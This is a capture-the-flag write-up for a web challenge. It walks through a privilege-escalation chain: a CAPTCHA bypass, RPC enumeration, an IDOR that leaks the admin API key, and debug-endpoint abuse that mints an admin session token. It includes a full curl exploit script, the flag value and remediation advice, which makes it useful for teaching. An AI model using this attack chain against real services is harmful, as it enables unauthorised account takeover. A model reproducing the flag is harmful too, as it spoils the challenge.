@@ -1,0 +1,110 @@
+Birth of an Admin - Writeup
+============================
+
+Challenge: http://challenge.tcshackquest.com:34912/
+Flag: HQ11{843deb2ed12f01e864d7c5caedc9817d}
+
+Overview
+--------
+The challenge is a gamified CTF where we start as a guest user and must escalate to admin to view the secret. The application exposes a JSON-RPC API with internal methods that have improper authorization checks.
+
+Vulnerability Chain
+-------------------
+
+1. Guest Authentication
+   - Default credentials: `ctfplayer@hq.com` / `welcome123`
+   - POST `/api/auth/login` returns a session token for a regular user (role: "user")
+
+2. Service Discovery & CAPTCHA Bypass
+   - The `/api/docs` endpoint includes a `Link` header pointing to `/_discovery`
+   - Accessing `/_discovery` requires solving a CAPTCHA at `/_discovery/captcha`
+   - The CAPTCHA is an SVG containing a math expression (e.g., "0x45 + 0xC8 = ?" or "135 mod 19 = ?")
+   - Solving it returns an `X-Discovery-Token` valid for 600 seconds
+
+3. JSON-RPC Method Enumeration
+   - With the discovery token, we can call `system.listAllMethods` via POST `/api/rpc`
+   - This reveals 15 RPC methods including internal/admin/debug endpoints
+   - Critical finding: `admin.getUserDetails` has `requiresAdmin: false` but returns full admin user details including their API key
+
+4. IDOR / Broken Access Control (admin.getUserDetails)
+   - Method: `admin.getUserDetails` with parameter `userId`
+   - Despite being in "admin" category, it does NOT require admin role (`requiresAdmin: false`)
+   - Calling with `userId: 1` returns the admin user object:
+     - API Key: `hvn_adm_bd146ce5bce4bf529cebc886c6aaa3ef0d16ac84c653c68c`
+     - Role: admin
+     - Full permissions including "debug"
+
+5. Debug Endpoint Abuse (debug.getSessionToken)
+   - Method: `debug.getSessionToken` accepts an `apiKey` parameter
+   - Generates a valid session token for any API key (intended for debugging)
+   - Using the admin's API key from step 4, we get an admin session token with `role: "admin"`
+
+6. Flag Retrieval
+   - Access `/secrets` with the admin session token in `Authorization: Bearer` header
+   - Returns the flag: `HQ11{843deb2ed12f01e864d7c5caedc9817d}`
+
+Root Causes
+-----------
+1. **Missing Authorization Check**: `admin.getUserDetails` is categorized as admin but `requiresAdmin: false` allows any authenticated user to enumerate all users
+2. **Excessive Debug Endpoint**: `debug.getSessionToken` allows session token generation for any API key without proper restrictions
+3. **Information Exposure**: Admin API key returned in user details response
+4. **CAPTCHA as Only Barrier**: Service discovery only protected by a simple math CAPTCHA
+
+Exploitation Commands
+---------------------
+
+```bash
+# 1. Login as guest
+TOKEN=$(curl -s -X POST http://challenge.tcshackquest.com:34912/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"ctfplayer@hq.com","password":"welcome123"}' | \
+  python3 -c "import sys,json; print(json.load(sys.stdin)['token'])")
+
+# 2. Get and solve CAPTCHA
+CAPTCHA=$(curl -sS http://challenge.tcshackquest.com:34912/_discovery/captcha)
+# Parse SVG to extract math expression (e.g., "0x45 + 0xC8" or "135 mod 19")
+# Compute answer...
+
+# 3. Verify CAPTCHA to get discovery token
+DISCOVERY_TOKEN=$(curl -s -X POST http://challenge.tcshackquest.com:34912/_discovery/captcha/verify \
+  -H "Content-Type: application/json" \
+  -d "{\"challengeId\":\"$CHALLENGE_ID\",\"answer\":$ANSWER}" | \
+  python3 -c "import sys,json; print(json.load(sys.stdin)['X-Discovery-Token'])")
+
+# 4. Get admin API key via IDOR
+ADMIN_API_KEY=$(curl -s -X POST http://challenge.tcshackquest.com:34912/api/rpc \
+  -H "Content-Type: application/json" \
+  -H "X-Discovery-Token: $DISCOVERY_TOKEN" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"jsonrpc":"2.0","method":"admin.getUserDetails","params":{"userId":1},"id":1}' | \
+  python3 -c "import sys,json; print(json.load(sys.stdin)['result']['apiKey'])")
+
+# 5. Generate admin session token
+ADMIN_TOKEN=$(curl -s -X POST http://challenge.tcshackquest.com:34912/api/rpc \
+  -H "Content-Type: application/json" \
+  -H "X-Discovery-Token: $DISCOVERY_TOKEN" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d "{\"jsonrpc\":\"2.0\",\"method\":\"debug.getSessionToken\",\"params\":{\"apiKey\":\"$ADMIN_API_KEY\"},\"id\":1}" | \
+  python3 -c "import sys,json; print(json.load(sys.stdin)['result']['sessionToken'])")
+
+# 6. Get flag
+curl -s -H "Authorization: Bearer $ADMIN_TOKEN" \
+  http://challenge.tcshackquest.com:34912/secrets | grep -o 'HQ11{[^}]*}'
+```
+
+Remediation
+-----------
+1. Enforce `requiresAdmin: true` on all admin-category RPC methods
+2. Remove or restrict `debug.getSessionToken` in production
+3. Never return API keys in user detail responses
+4. Implement proper RBAC checks at the method level, not just category level
+5. Use stronger authentication for service discovery (not just a math CAPTCHA)
+
+Timeline
+--------
+- Recon: ~5 min (found /api/docs, /_discovery, JSON-RPC)
+- CAPTCHA solving: ~3 min (parsed SVG, computed answer)
+- RPC enumeration: ~2 min (found admin.getUserDetails)
+- IDOR exploitation: ~1 min (got admin API key)
+- Token generation: ~1 min (debug.getSessionToken)
+- Flag retrieval: ~30 sec
